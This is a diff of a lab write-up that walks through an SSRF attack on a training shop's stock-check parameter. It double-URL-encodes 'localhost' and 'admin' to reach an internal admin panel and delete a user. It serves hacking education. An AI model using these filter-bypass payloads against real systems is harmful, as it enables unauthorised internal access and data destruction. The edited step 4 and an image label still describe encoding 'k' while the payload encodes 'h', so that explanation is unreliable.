@@ -264,7 +264,7 @@ The developer has deployed two weak anti-SSRF defenses that you will need to byp
 
 ![Localhost blocked](images/lab-0.3-ssrf-with-blacklist-based-input-filter/04-localhost-blocked-400.png)
 
-![Double-encode k - localhost root](images/lab-0.3-ssrf-with-blacklist-based-input-filter/05-double-encode-k-localhost-root.png)
+![Double-encode k - localhost root](images/lab-0.3-ssrf-with-blacklist-based-input-filter/05-double-encode-h-localhost-root.png)
 
 ![Double-encode h - admin still blocked](images/lab-0.3-ssrf-with-blacklist-based-input-filter/06-double-encode-h-admin-blocked-400.png)
 
@@ -283,10 +283,10 @@ The developer has deployed two weak anti-SSRF defenses that you will need to byp
 1. Open a product page and click **Check stock**.
 2. Intercept `POST /product/stock` in Burp Suite and locate the `stockApi` parameter (original value points to `http://stock.weliketoshop.net:8080/product/stock/check?productId=1&storeId=1`).
 3. Test `stockApi=http://localhost/` → `400` "External stock check blocked for security reasons" (blacklist defense is active).
-4. Bypass the `localhost` string with double URL encoding, e.g. `http://Local%256B0st/` (`%256B` → `%6B` → `k`) — homepage is fetched.
-5. Test `http://local%25680st/admin/` (`%2568` → `%68` → `h`) → still `400` blocked.
-6. Double-encode the `a` in `admin` too: `http://Local%25680st/%2561dmin/` (`%2561` → `%61` → `a`) → admin panel returned.
-7. Find the deletion endpoint for `carlos` and apply the same encoding: `stockApi=http://Local%25680st/%2561dmin/delete?username=carlos` → `302` redirect back to `/admin`.
+4. Bypass the `localhost` string with double URL encoding, e.g. `http://Local%2568ost/` (`%256B` → `%6B` → `k`) — homepage is fetched.
+5. Test `http://local%2568ost/admin/` (`%2568` → `%68` → `h`) → still `400` blocked.
+6. Double-encode the `a` in `admin` too: `http://Local%2568ost/%2561dmin/` (`%2561` → `%61` → `a`) → admin panel returned.
+7. Find the deletion endpoint for `carlos` and apply the same encoding: `stockApi=http://Local%2568ost/%2561dmin/delete?username=carlos` → `302` redirect back to `/admin`.
 8. Verify the lab banner: "Congratulations, you solved the lab!"
 
 ##### Reference
